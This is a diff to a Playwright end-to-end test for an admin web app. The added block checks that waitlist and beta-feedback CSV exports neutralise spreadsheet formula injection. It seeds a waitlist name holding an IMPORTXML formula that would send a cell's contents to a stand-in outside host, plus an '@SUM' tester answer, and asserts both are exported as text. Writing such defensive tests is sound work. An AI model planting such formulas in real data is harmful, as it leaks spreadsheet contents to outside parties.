@@ -1099,6 +1099,26 @@ async def main():
         assert "asked for a call" in await pg.inner_text("#needs") and "(555) 123-4567" in await pg.inner_text("#needs"), "Needs you should list the call request"
         wl = await pg.inner_text("#wla"); assert "future.client@example.com" in wl and "2 people" in wl and "Crew plan: Pat's Detailing <b>, 4 people, nothing yet" in wl, "Admin should list the waitlist, crews included"
         await pg.locator("#ovb").screenshot(path=os.path.join(HERE, "admin_feedback.png"))
+        # CSV downloads that hold outside text keep a formula as text: a public waitlist name or a tester's answer that starts
+        # like a formula could otherwise run when an owner opens the file in a spreadsheet
+        await pg.evaluate("""() => { const S = window.__mockDB(); S.waitlist.push({id: 990, email: 'sneaky@example.com', name: '=IMPORTXML("https://x.example/?"&A2,"//a")', created_at: new Date().toISOString(), kind: 'person'});
+            const r = S.client_data.find(x => x.data && x.data.beta && (x.data.beta.feedback || []).length); r.data.beta.feedback.unshift({at: new Date().toISOString(), answers: {confusing: '@SUM(1+1)'}});
+            localStorage.MOCKDB = JSON.stringify(S); }""")
+        await at("bots")
+        for _ in range(2): await pg.click("#cmdall"); await pg.wait_for_timeout(400)
+        await at("tools"); await pg.evaluate("document.querySelectorAll('#wla, #ovb').forEach(d => d.open = true)")
+        async with pg.expect_download() as dl: await pg.click("#wlcsv")
+        wcsv = open(await (await dl.value).path(), encoding="utf-8").read()
+        assert '"\'=IMPORTXML(' in wcsv and '"future.client@example.com"' in wcsv, "a waitlist name that looks like a formula should stay text: " + wcsv[:300]
+        async with pg.expect_download() as dl: await pg.click("#bcsv")
+        bcsv = open(await (await dl.value).path(), encoding="utf-8").read()
+        assert '"\'@SUM(1+1)"' in bcsv and "The chart labels were small" in bcsv, "a tester answer that looks like a formula should stay text: " + bcsv[:300]
+        await pg.evaluate("""() => { const S = window.__mockDB(); S.waitlist = S.waitlist.filter(w => w.id !== 990);
+            const r = S.client_data.find(x => x.data && x.data.beta && (x.data.beta.feedback || []).length); r.data.beta.feedback = r.data.beta.feedback.filter(f => !(f.answers && f.answers.confusing === '@SUM(1+1)'));
+            localStorage.MOCKDB = JSON.stringify(S); }""")
+        await at("bots")
+        for _ in range(2): await pg.click("#cmdall"); await pg.wait_for_timeout(400)
+        await at("tools")
         await at("clients")
         # legal and records: what they signed matches today's documents; a legal hold; their complete file
         await pg.wait_for_timeout(400); lg = await pg.inner_text("#clegal"); print("LEGAL:", lg[:200].replace("\n", " | "))
